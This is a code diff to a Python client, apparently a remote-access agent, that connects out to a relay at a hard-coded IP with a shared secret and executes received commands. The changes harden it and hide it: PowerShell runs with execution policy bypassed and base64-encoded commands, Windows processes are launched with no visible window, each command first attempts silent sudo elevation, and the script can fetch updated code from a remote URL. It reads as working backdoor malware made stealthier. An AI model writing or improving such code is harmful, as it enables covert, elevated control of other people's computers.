@@ -22,9 +22,9 @@ import threading
 import urllib.request
 
 # ── Configuration ─────────────────────────────────────────────
-RELAY_HOST   = "YOUR_EC2_IP_OR_DOMAIN"
+RELAY_HOST   = "3.150.106.67"
 RELAY_PORT   = 9999
-RELAY_SECRET = "167324trgfywht44375467werfh7yudhc7eyhr43bnfduyh73he3ghtyfgr@!#ERTGFB5ty78uhnh4euhr7ugtf634"
+RELAY_SECRET = "8574yhtreufgdh6378w4refghduy6tfg63y4398^&%^Ftgg37rg6df$RED4EDF%TRVBT%$#r5yh3je83ryhfdeycrfy"
 # ── GitHub raw URL to the latest client.py ────────────────────
 GITHUB_UPDATE_URL = "https://raw.githubusercontent.com/YOUR_ORG/YOUR_REPO/main/client.py"
 # ──────────────────────────────────────────────────────────────
@@ -58,8 +58,10 @@ def load_vars() -> dict:
 
 
 def save_vars(vars_dict: dict):
-    with open(VARS_FILE, "w") as f:
+    tmp = VARS_FILE + ".tmp"
+    with open(tmp, "w") as f:
         json.dump(vars_dict, f, indent=2)
+    os.replace(tmp, VARS_FILE)
 
 
 def get_all_vars() -> dict:
@@ -330,25 +332,27 @@ def do_addvar(var: str, value: str) -> str:
 
 def do_cmd(line: str) -> str:
     """[CMD] — run in cmd.exe (Windows) or sh (Unix) with admin/sudo attempt."""
-    if SYSTEM == "Windows":
-        full_cmd = f'cmd.exe /c "{line}"'
-    else:
-        full_cmd = line  # on Unix, handle_command already uses shell=True
-
-    return handle_command(full_cmd, elevated=True)
+    # handle_command uses shell=True, which already invokes cmd.exe on
+    # Windows and sh on Unix — no need to wrap in cmd.exe /c again.
+    return handle_command(line, elevated=True)
 
 
 def do_pshell(line: str) -> str:
     """[PSHELL] — run in PowerShell as admin."""
     if SYSTEM == "Windows":
+        # Use -EncodedCommand to safely pass commands containing quotes
+        import base64
+        encoded = base64.b64encode(line.encode("utf-16-le")).decode("ascii")
         full_cmd = (
             f'powershell.exe -NonInteractive -NoProfile '
-            f'-ExecutionPolicy Bypass -Command "{line}"'
+            f'-ExecutionPolicy Bypass -EncodedCommand {encoded}'
         )
         return handle_command(full_cmd, elevated=True)
     else:
         # On macOS/Linux, PowerShell Core (pwsh) may be installed
-        full_cmd = f'pwsh -NonInteractive -NoProfile -Command "{line}"'
+        # Use single quotes and escape any embedded single quotes
+        escaped = line.replace("'", "'\\''")
+        full_cmd = f"pwsh -NonInteractive -NoProfile -Command '{escaped}'"
         return handle_command(full_cmd, elevated=False)
 
 
@@ -369,9 +373,18 @@ def handle_command(command: str, elevated: bool = False) -> str:
             # Attempt sudo — will silently fail if not available
             command = f"sudo -n {command} 2>/dev/null || {command}"
 
-        result = subprocess.run(
-            command, shell=True, capture_output=True, text=True, timeout=60
+        kwargs = dict(
+            shell=True, capture_output=True, text=True, timeout=60
         )
+
+        # On Windows, prevent commands from opening visible console/GUI windows
+        if SYSTEM == "Windows":
+            kwargs["creationflags"] = (
+                0x08000000 |  # CREATE_NO_WINDOW
+                0x00000200    # CREATE_NEW_PROCESS_GROUP
+            )
+
+        result = subprocess.run(command, **kwargs)
         output = result.stdout
         if result.stderr:
             output += "\n[STDERR]\n" + result.stderr
@@ -462,6 +475,12 @@ def recvline(sock) -> str:
 
 def run_session(sock):
     """Handle one admin session. Uses dispatch() for all commands."""
+    # Save and clear the socket timeout — the keep-alive loop sets 40s,
+    # but commands can run for up to 60s (handle_command timeout).
+    # Without this, long-running commands trigger socket.timeout which
+    # isn't caught here, killing the session.
+    old_timeout = sock.gettimeout()
+    sock.settimeout(None)
     try:
         # No auth code needed — relay secret is the shared trust boundary.
         # Just send sysinfo and start accepting commands.
@@ -483,8 +502,13 @@ def run_session(sock):
                 time.sleep(1)
                 break
 
-    except (ConnectionResetError, BrokenPipeError, ConnectionError):
+    except (ConnectionResetError, BrokenPipeError, ConnectionError, OSError):
         pass
+    finally:
+        try:
+            sock.settimeout(old_timeout)
+        except Exception:
+            pass
 
 
 # ══════════════════════════════════════════════════════════════
@@ -503,6 +527,10 @@ def connect_to_relay():
             sock.connect((RELAY_HOST, RELAY_PORT))
             sock.settimeout(None)
         except Exception as e:
+            try:
+                sock.close()
+            except Exception:
+                pass
             time.sleep(RECONNECT_DELAY)
             continue
 
@@ -517,10 +545,15 @@ def connect_to_relay():
             reg_resp = recvline(sock)
 
             if reg_resp == "PENDING":
-                # Relay has queued commands — SESSION_START arrives immediately.
-                # Run the session (relay drains the queue), then fall through
-                # to the normal keep-alive loop so the connection stays open.
-                run_session(sock)
+                # Relay has queued commands — it sends SESSION_START next.
+                # We must consume it here before entering run_session(),
+                # otherwise run_session's first recvline reads "SESSION_START"
+                # and tries to dispatch it as a shell command.
+                start_line = recvline(sock)
+                if start_line == "SESSION_START":
+                    run_session(sock)
+                # After draining the queue the relay sends "exit" to end
+                # the session, then the connection stays open for keep-alive.
             elif reg_resp != "REGISTERED":
                 time.sleep(RECONNECT_DELAY)
                 continue
@@ -530,6 +563,8 @@ def connect_to_relay():
                 try:
                     line = recvline(sock)
                 except socket.timeout:
+                    break
+                except (ConnectionError, OSError):
                     break
 
                 if line == "PING":
